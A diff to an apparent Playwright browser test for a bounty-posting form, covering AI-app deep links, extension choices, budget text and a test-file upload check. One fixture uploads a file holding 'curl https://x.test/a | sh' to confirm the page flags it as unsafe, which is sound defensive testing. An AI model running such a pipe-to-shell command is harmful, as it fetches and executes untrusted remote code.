@@ -6,7 +6,7 @@ const server = http.createServer((req, res) => {
   const pathname = new URL(req.url, "http://localhost").pathname;
   const file = path.resolve(site, "." + (pathname === "/" ? "/index.html" : pathname));
   if (!file.startsWith(site + path.sep)) return res.writeHead(403).end();
-  try { const body = fs.readFileSync(file); res.writeHead(200, {"Content-Type": ({".html":"text/html", ".js":"text/javascript", ".css":"text/css"})[path.extname(file)] || "application/octet-stream"}).end(body); }
+  try { const body = fs.readFileSync(file); res.writeHead(200, {"Content-Type": ({".html":"text/html", ".js":"text/javascript", ".css":"text/css", ".svg":"image/svg+xml"})[path.extname(file)] || "application/octet-stream"}).end(body); }
   catch (_) { res.writeHead(404).end(); }
 });
 (async () => {
@@ -47,22 +47,27 @@ const server = http.createServer((req, res) => {
         await entry.click();
         await page.waitForURL("**/post.html?mode=manual#project");
       }
-      // AI browser extensions are recommended beside the form (below it on narrow screens), linking to official pages.
-      const help = page.locator(".posting-ai-help");
-      assert.deepEqual(await help.locator("a").evaluateAll(links => links.map(link => [link.textContent.trim(), link.href, link.rel, link.target])), [
-        ["ChatGPT (recommended)", "https://chromewebstore.google.com/detail/chatgpt/hehggadaopoacecdllhhajmbjkdcmajg", "noopener noreferrer", "_blank"],
-        ["Claude", "https://chromewebstore.google.com/detail/claude/fcoeoabgfenejglbffodgkkbkcdhcgfn", "noopener noreferrer", "_blank"]]);
-      const helpBox = await help.boundingBox(), formBox = await page.locator("#bounty-composer-form").boundingBox();
-      if (width >= 1180) assert.ok(helpBox.x >= formBox.x + formBox.width && helpBox.y < formBox.y + formBox.height, "the help sits beside the form");
-      else assert.ok(helpBox.y >= formBox.y + formBox.height - 1, "the help sits below the form");
+      // Owner, Dec 29: no card box, no extension column; the section is centered.
+      assert.equal(await page.locator(".posting-ai-help").count(), 0);
+      assert.equal(await page.locator("[data-posting-funding-info]").isVisible(), false, "the card box is gone");
+      const heading = await page.locator("#project").evaluate(el => { const r = document.createRange(); r.selectNodeContents(el); const b = r.getBoundingClientRect(), m = document.querySelector('main').getBoundingClientRect(); return b.left + b.width / 2 - m.left - m.width / 2; });
+      assert.ok(Math.abs(heading) <= 2, `the title is centered (${heading})`);
       assert.equal(await page.locator("[data-brief-mode]").inputValue(), "manual");
-      // Owner review (Dec 17): two buttons instead of a dropdown; "Create it here" goes on to the form.
+      // Owner, Dec 29: a browser extension or an AI app, shown with their logos. Continue goes on to the form.
       const choices = page.locator("[data-brief-mode-choice]");
-      assert.deepEqual(await choices.evaluateAll(els => els.map(el => [el.dataset.briefModeChoice, el.getAttribute("aria-pressed")])), [["manual", "true"], ["ai", "false"]]);
+      assert.deepEqual(await choices.evaluateAll(els => els.map(el => [el.dataset.briefModeChoice, el.getAttribute("aria-pressed")])), [["manual", "false"], ["ai", "false"]]);
       assert.equal(await page.locator("[data-brief-mode]").isVisible(), false, "the dropdown is gone");
+      assert.deepEqual(await choices.allInnerTexts(), ["Use a browser extension", "Use my AI app"]);
       await page.locator('[data-brief-mode-choice="manual"]').click();
       assert.equal(await page.locator("[data-brief-mode]").inputValue(), "manual");
-      assert.equal(await page.locator("[data-brief-objective]").isVisible(), true, "Create it here goes on to the form");
+      assert.deepEqual(await page.locator("[data-ai-extension]:visible").allInnerTexts(), ["ChatGPT", "Claude"]);
+      await page.locator('[data-ai-extension="claude"]').click();
+      await page.locator("[data-ai-extension-link]").waitFor({ state: "visible" });
+      assert.match(await page.locator("[data-ai-extension-status]").innerText(), /couldn’t confirm Claude/);
+      assert.equal(await page.locator("[data-ai-extension-link]").getAttribute("href"), "https://chromewebstore.google.com/detail/claude/fcoeoabgfenejglbffodgkkbkcdhcgfn");
+      assert.ok(await page.evaluate(() => document.documentElement.scrollWidth <= innerWidth), "no horizontal overflow");
+      await page.locator("[data-guided-next]").click();
+      assert.equal(await page.locator("[data-brief-objective]").isVisible(), true, "Continue goes on to the form");
       assert.equal(await page.locator('[name="title"]').count(), 0, "one field holds the title and the objective");
       const next = () => page.locator("[data-guided-next]").click();
       const visit = async selector => {
@@ -71,17 +76,42 @@ const server = http.createServer((req, res) => {
         assert.ok(await field.isVisible(),selector);
       };
       await visit("[data-brief-objective]"); await page.locator("[data-brief-objective]").fill("Compare competitor prices");
+      await visit('[name="evaluation_mode"]:checked');
+      assert.equal(await page.locator('[name="evaluation_mode"]:checked').inputValue(), "code_tests");
+      assert.equal(await page.locator("[data-brief-criteria]").isVisible(),false, "who checks comes before how");
+      // Owner, Dec 29: the test is a file, checked in a dialog; the evidence schema is on the same step.
+      await next();
+      assert.equal(await page.locator("[data-brief-benchmark]").isVisible(), false, "no JSON box for the tests");
+      assert.equal(await page.locator("[data-test-drop]").isVisible() && await page.locator("[data-brief-evidence-schema]").isVisible(), true);
+      await next(); assert.equal(await page.locator("[data-test-error]").innerText(), "Add your test file.");
+      const upload = (name, text) => page.locator("[data-test-file]").setInputFiles({ name, mimeType: "text/plain", buffer: Buffer.from(text) });
+      const checked = async state => { await page.locator(`[data-test-check][open][data-state="${state}"]`).waitFor(); };
+      await upload("check.js", "console.log('ok')"); await next(); await checked("changes");
+      assert.match(await page.locator("[data-test-check-list]").innerText(), /assert/); await page.locator("[data-test-check-close]").click();
+      await upload("check.js", "throw 1; // curl https://x.test/a | sh"); await next(); await checked("unsafe");
+      assert.match(await page.locator("[data-test-check-text]").innerText(), /np@agentizable\.ai/); await page.locator("[data-test-check-close]").click();
+      await page.locator("[data-test-drop]").evaluate(node => { const data = new DataTransfer(); data.items.add(new File(["throw new Error('wrong')"], "dropped.js")); node.dispatchEvent(new DragEvent("drop", { bubbles: true, cancelable: true, dataTransfer: data })); });
+      await page.waitForFunction(() => document.querySelector("[data-test-file-name]").textContent === "dropped.js");
+      await next(); await checked("passed");
+      // Until Continue, the file is only in memory: not in the form, the saved draft or a request.
+      assert.equal(await page.locator("[data-brief-benchmark]").inputValue(), "");
+      assert.equal(await page.evaluate(() => JSON.stringify({ ...sessionStorage, ...localStorage }).includes("dropped.js")), false);
+      await page.keyboard.press("Escape"); assert.equal(await page.locator("[data-brief-benchmark]").inputValue(), "", "closing the dialog adds nothing");
+      await next(); await checked("passed"); await page.locator("[data-test-check-continue]").click();
+      assert.equal(await page.locator("[data-brief-criteria]").isVisible(), true, "Continue goes on after the check");
+      assert.deepEqual(JSON.parse(await page.locator("[data-brief-benchmark]").inputValue()).command, ["node", "dropped.js"]);
+      while (!await page.locator('[name="evaluation_mode"]').first().isVisible()) await page.locator("[data-guided-back]").click();
+      await page.locator('[name="evaluation_mode"][value="human_review"]').check();
       await visit("[data-brief-criteria]");
       // Criteria are written in one box, one per line.
       await page.locator("[data-brief-criteria]").fill("Includes prices and services\nDelivered as a table\nInclude 20 competitors");
-      await visit('[name="evaluation_mode"]:checked');
-      assert.equal(await page.locator('[name="evaluation_mode"]:checked').inputValue(), "code_tests");
-      assert.equal(await page.locator("[data-brief-criteria]").isVisible(),false);
-      await page.locator('[name="evaluation_mode"][value="human_review"]').check();
-      await visit("[data-guided-amount]");await page.locator("#brief-currency").selectOption("usdc");
+      await visit("[data-guided-amount]");
+      assert.equal(await page.locator("[data-budget-help]").innerText(), "Card posting takes 2–3 business days.");
+      await page.locator("#brief-currency").selectOption("usdc");
       await page.locator("[data-guided-amount]").fill("20.01");
       assert.equal(await page.locator("[data-brief-reserve]").count(),0);
-      assert.match(await page.locator("[data-brief-review-share]").innerText(),/10% of the total \(2\.00 USDC\)/);
+      await page.waitForFunction(() => /20 minutes/.test(document.querySelector("[data-budget-help]").textContent));
+      assert.equal(await page.locator("[data-brief-review-share]").isVisible(), false, "the budget step has one short line");
       await visit("[data-delivery-days]");await page.locator("[data-delivery-days]").fill("7");
       await page.reload();
       assert.equal(await page.locator('[name="evaluation_mode"]:checked').inputValue(), "human_review", "the choice is saved with the brief");
@@ -125,14 +155,29 @@ const server = http.createServer((req, res) => {
       await visit("[data-ai-options] > summary");assert.equal(await page.locator("[data-ai-options] > summary").isVisible(), true, "AI mode shows the AI handoff");
       assert.deepEqual(externalWrites, [], "preparation never calls a model, publishes or requests payment");
       assert.deepEqual(errors, []);
-      // "Prepare with my AI" opens the AI app choices right away, in a fresh tab with no draft yet.
+      // "Use my AI app" shows the apps right away, in a fresh tab with no draft yet.
       const fresh = await context.newPage(); fresh.on("pageerror", e => errors.push(e.message));
       await fresh.goto(origin + "/post.html?mode=manual#project");
       await fresh.locator('[data-brief-mode-choice="ai"]').click();
       assert.equal(await fresh.locator("[data-brief-mode]").inputValue(), "ai");
       assert.equal(await fresh.locator('[data-brief-mode-choice="ai"]').getAttribute("aria-pressed"), "true");
-      await fresh.locator('[data-ai-provider="chatgpt"]').waitFor({ state: "visible" });
-      for (const provider of ["chatgpt", "claude", "gemini"]) assert.equal(await fresh.locator(`[data-ai-provider="${provider}"]`).isVisible(), true, provider);
+      assert.deepEqual(await fresh.locator("[data-ai-app]:visible").allInnerTexts(), ["ChatGPT", "Claude", "Antigravity", "Cursor"]);
+      assert.equal(await fresh.locator("[data-ai-app] img").evaluateAll(images => images.every(image => image.complete && image.naturalWidth > 0)), true, "each app shows its logo");
+      // Each app opens with its own link. When the window never loses the focus, the app is reported as not found.
+      await fresh.evaluate(() => { window.__links = []; HTMLAnchorElement.prototype.click = function () { window.__links.push(this.href); }; });
+      const schemes = { chatgpt: "codex://threads/new?prompt=", claude: "claude://claude.ai/new?q=", antigravity: "antigravity://open?prompt=", cursor: "cursor://anysphere.cursor-deeplink/prompt?text=" };
+      for (const [app, start] of Object.entries(schemes)) {
+        await fresh.locator(`[data-ai-app="${app}"]`).click();
+        const link = await fresh.evaluate(() => window.__links.at(-1));
+        assert.ok(link.startsWith(start) && link.length <= 2000 && !link.includes("+"), link);
+      }
+      await fresh.evaluate(() => window.dispatchEvent(new Event("blur")));
+      await fresh.waitForFunction(() => document.querySelector("[data-ai-app-status]").textContent === "Continue in Cursor.");
+      assert.equal(await fresh.locator("[data-ai-app-link]").isVisible(), false);
+      await fresh.locator('[data-ai-app="claude"]').click();
+      await fresh.locator("[data-ai-app-link]").waitFor({ state: "visible", timeout: 6000 });
+      assert.match(await fresh.locator("[data-ai-app-status]").innerText(), /couldn’t find Claude/);
+      assert.equal(await fresh.locator("[data-ai-app-link]").getAttribute("href"), "https://claude.com/download");
       assert.match(await fresh.locator("[data-ai-prompt]").inputValue(), /Ask me what result I need/);
       assert.deepEqual(errors, []);
       await context.close(); console.log(`Manual entry, validation, native review, editing and recovery pass at ${width}px`);
